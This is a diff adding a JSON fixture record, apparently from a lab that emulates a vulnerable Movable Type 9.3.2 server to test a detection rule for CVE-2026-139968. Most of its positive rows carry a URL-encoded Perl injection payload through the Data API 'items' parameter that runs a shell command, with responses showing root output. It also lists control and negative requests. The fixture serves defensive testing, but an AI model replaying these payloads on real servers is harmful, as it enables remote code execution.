@@ -1,0 +1,448 @@
+{
+  "app": "app/mtlisting.py",
+  "app_sha256": "1ba689e93276f454ef289ce59b6f565e7eda99d4ed655b05696108af97ccfd5b",
+  "arm": "vuln",
+  "base_image": "docker.io/library/alpine:3.20",
+  "build": "sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=vuln -t localhost/ff-mt-139968:9.3.2-vuln /tmp/ff-mt-139968-stage",
+  "container": "ff-mt-139968-vuln",
+  "cve": "CVE-2026-139968",
+  "entry_sha256": "178ef816d36008479af1988ea235366816bb177ee1287c60651958607f261828",
+  "generated_by": "lab/mt-139968/gen_store_entry.py",
+  "host": "ff-apache02",
+  "image": "localhost/ff-mt-139968:9.3.2-vuln",
+  "ip": "10.20.0.226",
+  "legacy_validate_item": false,
+  "perl_output": {
+    "id": "uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\n"
+  },
+  "port": "8192",
+  "product": "Movable Type",
+  "release": "9.3.2",
+  "routes": [
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v2/sites - the sites list endpoint carrying the two __legacy filter items: the endpoint the reference PoC captured, evidence/poc-vuln.txt and poc-patched.txt",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v2/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v3/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here, listed in its lab notes rather than its evidence",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v3/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v4/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here, listed in its lab notes rather than its evidence",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v4/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v5/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here, listed in its lab notes rather than its evidence",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v5/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v6/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here, listed in its lab notes rather than its evidence",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v6/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v7/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here, listed in its lab notes rather than its evidence",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v7/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v2/users - the users list endpoint carrying the two __legacy filter items: reference PoC ran code here",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v2/users?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v1/users/1/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v1/users/1/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "data_api_inject",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v2/users/1/sites - the sites list endpoint carrying the two __legacy filter items: reference PoC ran code here",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v2/users/1/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":{\"code\":500,\"message\":\"A534773212294uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\nB7a66b7edab28 at (eval 1) line 1.\\n\"}}",
+        "body_sha256": "bbe0ca0089ebd4c6781854aa163aa70a736009f521cfb852afb02e624510b468",
+        "bytes": 214,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 500
+      },
+      "body": "__method=GET&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "group": "positive",
+      "kind": "data_api_inject_body",
+      "method": "POST",
+      "note": "POST /cgi-bin/mt/mt-data-api.cgi/v2/sites with body __method=GET&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D - the form-based spelling of the same request, which the reference PoC also ran on both releases and which no path-only rule keyed on the query string can distinguish from a normal POST",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v2/sites",
+      "request_body": "__method=GET&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"items\":[],\"totalResults\":0}",
+        "body_sha256": "62b72c95827004a815fc98b88fa5ad8dae16259fc82d0d7e1ab27210b76a0cc9",
+        "bytes": 29,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "control",
+      "kind": "data_api_list",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt-data-api.cgi/v2/sites with no items parameter; the reference PoC sends it first as the target's baseline and both releases answer {\"items\":[],\"totalResults\":0}",
+      "request": "/cgi-bin/mt/mt-data-api.cgi/v2/sites",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "<!DOCTYPE html>\n<html lang=\"en\"><head><title>Halfmoon Bay Freight Ltd.</title>\n<meta charset=\"utf-8\"><meta name=\"generator\" content=\"Movable Type\">\n<link rel=\"stylesheet\" href=\"/mt/mt-static/support/theme_common_styles.css\"></head>\n<body class=\"mt-blog\"><h1><a href=\"/\">Halfmoon Bay Freight Ltd.</a></h1>\n<p>Dispatch notes, tide tables and the occasional incident report.</p>\n<ul>\n<li><a href=\"/2026-12-19/winter-schedule/index.html\">Winter schedule</a></li>\n<li><a href=\"/2026-12-12/ferry-berth-inspection/index.html\">Ferry berth inspection</a></li>\n</ul>\n<p class=\"powered\">Published with Movable Type.</p>\n</body></html>\n",
+        "body_sha256": "f937337c2e23d357fd360030ce0c698564469248d804c0a194bddf165bd78452",
+        "bytes": 624,
+        "headers": {
+          "Content-Type": "text/html; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "negative",
+      "kind": "static_index",
+      "method": "GET",
+      "note": "the vhost's published index page",
+      "request": "/index.html",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "<!DOCTYPE html>\n<html lang=\"en\"><head><title>404 Not Found</title></head>\n<body><h1>Not Found</h1><p>The requested URL was not found on this server.</p></body></html>\n",
+        "body_sha256": "870d2285e3990b8e1b53d44523a05105052ea98d762a0bd3c113a4d885a75bca",
+        "bytes": 167,
+        "headers": {
+          "Content-Type": "image/x-icon",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 404
+      },
+      "body": "",
+      "group": "negative",
+      "kind": "not_found",
+      "method": "GET",
+      "note": "not present on this vhost (404)",
+      "request": "/favicon.ico",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "<!DOCTYPE html>\n<html lang=\"en\"><head><title>404 Not Found</title></head>\n<body><h1>Not Found</h1><p>The requested URL was not found on this server.</p></body></html>\n",
+        "body_sha256": "870d2285e3990b8e1b53d44523a05105052ea98d762a0bd3c113a4d885a75bca",
+        "bytes": 167,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 404
+      },
+      "body": "",
+      "group": "negative",
+      "kind": "not_found",
+      "method": "GET",
+      "note": "not present on this vhost (404)",
+      "request": "/robots.txt",
+      "request_body": "",
+      "variant": "data_api_cgi_bin_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":\"Invalid request\\n\"}",
+        "body_sha256": "b6a9dc7540a5df4feda2d11b76bce87fca7f9e02ed981e4ee06bfbc59ba92997",
+        "bytes": 29,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "cms_filtered_list",
+      "method": "GET",
+      "note": "GET /cgi-bin/mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=<payload>; the reference PoC's attempt through the Admin Panel answered {\"error\":\"Invalid request\\n\"} on 9.3.2 with no code run, which is what this entry shields rather than what it proves",
+      "request": "/cgi-bin/mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":\"Invalid request\\n\"}",
+        "body_sha256": "b6a9dc7540a5df4feda2d11b76bce87fca7f9e02ed981e4ee06bfbc59ba92997",
+        "bytes": 29,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "cms_filtered_list",
+      "method": "POST",
+      "note": "POST of the same target, the second spelling the reference PoC tried; the answer is the same, and the row exists so the variant's fixture set records both request shapes the reference exercised",
+      "request": "/cgi-bin/mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":\"Invalid request\\n\"}",
+        "body_sha256": "b6a9dc7540a5df4feda2d11b76bce87fca7f9e02ed981e4ee06bfbc59ba92997",
+        "bytes": 29,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "cms_filtered_list",
+      "method": "GET",
+      "note": "GET /mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=<payload>; the reference PoC's attempt through the Admin Panel answered {\"error\":\"Invalid request\\n\"} on 9.3.2 with no code run, which is what this entry shields rather than what it proves",
+      "request": "/mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    },
+    {
+      "answer": {
+        "body": "{\"error\":\"Invalid request\\n\"}",
+        "body_sha256": "b6a9dc7540a5df4feda2d11b76bce87fca7f9e02ed981e4ee06bfbc59ba92997",
+        "bytes": 29,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 200
+      },
+      "body": "",
+      "group": "positive",
+      "kind": "cms_filtered_list",
+      "method": "POST",
+      "note": "POST of the same target, the second spelling the reference PoC tried; the answer is the same, and the row exists so the variant's fixture set records both request shapes the reference exercised",
+      "request": "/mt/mt.cgi?__mode=filtered_list&datasource=website&blog_id=0&items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20die%20join%28q%7B%7D%2C%20q%7BA534773212294%7D%2C%20scalar%28qx%7Bid%7D%29%2C%20q%7BB7a66b7edab28%7D%29%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%2C%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%22x%22%2C%22filter_key%22%3A%22k%22%7D%7D%5D",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    },
+    {
+      "answer": {
+        "body": "",
+        "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "bytes": 0,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Location": "/cgi-bin/mt/mt.cgi?__mode=login_form",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 302
+      },
+      "body": "",
+      "group": "negative",
+      "kind": "cms_login_redirect",
+      "method": "GET",
+      "note": "/cgi-bin/mt/mt.cgi with no query: 302 to the login form, the admin traffic the rule leaves alone",
+      "request": "/cgi-bin/mt/mt.cgi",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    },
+    {
+      "answer": {
+        "body": "",
+        "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "bytes": 0,
+        "headers": {
+          "Content-Type": "application/json; charset=utf-8",
+          "Location": "/mt/mt.cgi?__mode=login_form",
+          "Server": "Apache",
+          "X-MT-Version": "9.3.2"
+        },
+        "status": 302
+      },
+      "body": "",
+      "group": "negative",
+      "kind": "cms_login_redirect",
+      "method": "GET",
+      "note": "/mt/mt.cgi with no query: 302 to the login form, the admin traffic the rule leaves alone",
+      "request": "/mt/mt.cgi",
+      "request_body": "",
+      "variant": "mt_admin_filtered_list"
+    }
+  ],
+  "server": "mt.cgi and mt-data-api.cgi (Movable Type 9.3.2, emulated vhost)",
+  "version": "9.3.2",
+  "version_note": "The release the advisories name as the affected tip of the 9.3 line: JVN#87281170 lists Movable Type 9.3.2 and earlier, and the Six Apart advisory (MTC-32015) fixes it in 9.3.3, so 9.3.2 is named rather than chosen. Movable Type ships no container image and 9.3.2 is not downloadable without a licence, so the arm is lab/mt-139968/app/mtlisting.py - the same file that renders the entry - and not a vendored vendor tree. The base is alpine:3.20 with `apk add --no-cache python3 perl` (see Containerfile: the sibling lane's python:3.12-alpine has no perl, and this CVE's effect is Perl running). The reference PoC's own target marker was `/etc/movabletype-source` containing `mt9.3.2 88d3e2c325d3701a5ad5129dbc1fe90c6727fc2c`; this image records the version in the X-MT-Version header instead."
+}
